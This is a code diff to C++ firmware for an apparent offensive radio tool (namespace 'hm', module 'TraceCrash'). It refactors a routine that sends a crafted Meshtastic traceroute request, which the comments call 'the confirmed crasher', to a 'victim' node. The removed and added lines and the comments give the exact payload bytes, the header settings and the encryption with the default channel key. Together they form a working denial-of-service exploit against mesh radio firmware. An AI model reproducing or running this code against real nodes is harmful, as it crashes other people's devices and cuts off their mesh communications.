@@ -13,21 +13,9 @@
 #include "frame.h"
 #include "hackmesh.pb.h"
 #include "hm_log.h"
-#include "meshcrypto.h"
+#include "meshpkt.h"
 
 namespace hm {
-
-// Meshtastic PacketHeader — fixed 16-byte layout (little-endian on ESP32).
-struct __attribute__((packed)) MeshHeader {
-  uint32_t to;
-  uint32_t from;
-  uint32_t id;
-  uint8_t flags;
-  uint8_t channel;
-  uint8_t next_hop;
-  uint8_t relay_node;
-};
-static_assert(sizeof(MeshHeader) == 16, "header must be 16 bytes");
 
 static TraceCrash *s_inst = nullptr;
 
@@ -92,50 +80,20 @@ void TraceCrash::tick() {
 }
 
 void TraceCrash::fireOne(uint32_t from) {
-  // 1) The minimal traceroute REQUEST, byte-for-byte the confirmed crasher:
-  //    Data{portnum=TRACEROUTE_APP(70), want_response=true} with NO inner
-  //    RouteDiscovery payload and NO bitfield -> encodes to `08 46 18 01`.
-  hackmesh_MeshData d = hackmesh_MeshData_init_zero;
-  d.portnum = 70;          // TRACEROUTE_APP
-  d.want_response = true;  // makes the victim build+send a reply
-  // d.payload stays empty -> empty RouteDiscovery (the "pre-hop firmware" shape)
-  uint8_t dataBuf[16];
-  pb_ostream_t dos = pb_ostream_from_buffer(dataBuf, sizeof(dataBuf));
-  if (!pb_encode(&dos, hackmesh_MeshData_fields, &d)) return;
-
-  // 2) encrypt with the channel key (default if none supplied). Nonce = id+from.
-  uint32_t pid = esp_random();
-  uint8_t key[32];
-  size_t klen = meshExpandKey(key_, keyLen_, key);
-  if (!klen) {
-    memcpy(key, meshDefaultKey(), 16);
-    klen = 16;
-  }
-  uint8_t enc[16];
-  meshCrypt(key, klen, pid, from, dataBuf, enc, dos.bytes_written);
-
-  // 3) prepend the 16-byte header. hop_start == hop_limit (getHopsAway == 0 on
-  //    the victim, so it never inserts unknown hops), want_ack=0, next_hop/
-  //    relay_node zeroed — exactly the captured packet.
-  MeshHeader h;
-  h.to = target_;
-  h.from = from;
-  h.id = pid;
-  h.flags = (config.hop & 0x07) | ((config.hop & 0x07) << 5);
-  h.channel = channel_;
-  h.next_hop = 0;
-  h.relay_node = 0;
-
-  uint8_t pkt[sizeof(MeshHeader) + 16];
-  memcpy(pkt, &h, sizeof(h));
-  memcpy(pkt + sizeof(h), enc, dos.bytes_written);
-
-  Frame f;
-  f.dir = Frame::TX;
-  f.timestampMs = millis();
-  f.payload = pkt;
-  f.len = sizeof(h) + dos.bytes_written;
-  bus_->publish(f);
+  // The minimal traceroute REQUEST, byte-for-byte the confirmed crasher:
+  // Data{portnum=TRACEROUTE_APP(70), want_response=true} with NO inner
+  // RouteDiscovery payload and NO bitfield (meshSendPacket encodes `08 46 18 01`).
+  // Header: hop_start == hop_limit (getHopsAway == 0 on the victim, so it never
+  // inserts unknown hops), want_ack=0, next_hop/relay_node zeroed.
+  MeshSendOpts o;
+  o.to = target_;
+  o.from = from;
+  o.channel = channel_;
+  o.key = key_;
+  o.keyLen = keyLen_;
+  o.portnum = 70;          // TRACEROUTE_APP
+  o.wantResponse = true;   // makes the victim build+send a reply
+  meshSendPacket(bus_, o);
 }
 
 bool traceCrashRunning() { return s_inst && s_inst->running(); }
